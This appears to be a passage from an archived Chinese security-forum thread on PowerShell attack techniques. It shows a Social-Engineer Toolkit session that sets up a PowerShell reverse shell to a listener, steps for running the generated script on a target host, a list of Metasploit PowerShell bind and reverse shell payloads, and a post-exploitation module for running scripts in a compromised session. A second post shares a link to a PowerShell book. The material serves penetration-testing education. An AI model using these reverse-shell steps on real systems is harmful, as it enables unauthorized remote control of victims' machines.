+<pre><code>The Powershell Attack Vector module allows you to create PowerShell specific attacks. These attacks will allow you to use PowerShell which is available by default in all operating systems Windows Vista and above. PowerShell provides a fruitful  landscape for deploying payloads and performing functions that  do not get triggered by preventative technologies.
+
+   1) Powershell Alphanumeric Shellcode Injector
+   2) Powershell Reverse Shell
+   3) Powershell Bind Shell
+   4) Powershell Dump SAM Database
+
+  99) Return to Main Menu
+
+set:powershell&gt;2
+Enter the IPAddress or DNS name for the reverse host: 192.168.1.1
+set:powershell&gt; Enter the port for listener [443]:4455
+[*] Rewriting the powershell reverse shell with options
+[*] Exporting the powershell stuff to /root/.set/reports/powershell
+set&gt; Do you want to start a listener [yes/no]: yes
+Listening on 0.0.0.0:4455
+
+</code></pre>
+<p>执行完成后会将ps1脚本以txt格式输出到<code>/root/.set/reports/powershell/powershell.reverse.txt</code>中</p>
+<p>执行<code>mv powershell.reverse.txt powershell.reverse.ps1</code>将其重命名为ps1文件</p>
+<p>在目标主机执行该文件即可在Parrot的监听器中收到CMD shell</p>
+<h2>Metasploit</h2>
+<h3>Payload</h3>
+<p>msf中有8种powershell payload，分别为:</p>
+<pre><code>   payload/cmd/windows/powershell_bind_tcp                                         normal     Windows Interactive Powershell Session, Bind TCP
+   payload/cmd/windows/powershell_reverse_tcp                                      normal     Windows Interactive Powershell Session, Reverse TCP
+   payload/cmd/windows/reverse_powershell                                          normal     Windows Command Shell, Reverse TCP (via Powershell)
+   payload/windows/powershell_bind_tcp                                             normal     Windows Interactive Powershell Session, Bind TCP
+   payload/windows/powershell_reverse_tcp                                          normal     Windows Interactive Powershell Session, Reverse TCP
+   payload/windows/x64/powershell_bind_tcp                                         normal     Windows Interactive Powershell Session, Bind TCP
+   payload/windows/x64/powershell_reverse_tcp                                      normal     Windows Interactive Powershell Session, Reverse TCP
+</code></pre>
+<p>单纯生成Payload和接收shell可以参考<a href="../../../t/metasploit/196/index.html" rel="noopener noreferrer nofollow ugc">Metasploit基础使用</a>中的msfvenom和handler使用方法</p>
+<h3>使用msf注入powershell代码</h3>
+<p><em>使用前提是你已经拿到了session，需要使用powershell脚本去完成其他的工作</em></p>
+<pre><code>msf &gt; use post/windows/manage/exec_powershell
+msf post(windows/manage/exec_powershell) &gt; show options
+
+Module options (post/windows/manage/exec_powershell):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   SCRIPT                    yes       Path to the local PS script or command string to execute
+   SESSION                   yes       The session to run this module on.
+
+msf post(windows/manage/exec_powershell) &gt; 
+
+</code></pre></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p2" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(70 45% 37%)">L</span><a class="author" href="../../../archive.html?author=lee">lee</a><time class="stamp">2018-02-21 00:11</time><a href="#p2" class="number">#2</a></div><div class="text"><p>擦边分享一下关于PowerShell的书：<br>
+《Windows PowerShell实战指南（第2版）》[美]道·琼斯（作者）epub+mobi+azw3</p>
+<p><a class="" href="http://mebook.cc/19091.html" rel="noopener noreferrer nofollow ugc">http://mebook.cc/19091.html</a></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
